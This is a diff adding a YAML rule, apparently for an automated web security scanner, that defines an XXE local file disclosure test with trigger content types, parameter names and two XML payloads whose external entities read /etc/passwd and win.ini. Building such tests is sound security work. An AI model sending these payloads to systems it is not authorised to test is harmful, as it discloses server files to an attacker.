@@ -1,0 +1,26 @@
+id: xxe_local_file_leak
+name: XML External Entity Local File Disclosure
+category: XXE
+description: Injects SYSTEM entity declarations into XML payloads to disclose local files (/etc/passwd, win.ini).
+wstg_id: WSTG-INPV-07
+portswigger_category: xxe
+severity: CRITICAL
+triggers:
+  content_types:
+    - xml
+    - application/xml
+    - text/xml
+    - soap
+  param_names:
+    - xml
+    - data
+    - payload
+    - body
+mutations:
+  - label: xxe_posix_passwd
+    value: '<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]><root><data>&xxe;</data></root>'
+  - label: xxe_win_ini
+    value: '<?xml version="1.0" encoding="UTF-8"?><!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///c:/windows/win.ini"> ]><root><data>&xxe;</data></root>'
+rag_query: xml external entity xxe system file etc passwd
+invariant_type: xxe_invariant
+repeater_tab_prefix: AI-XXE
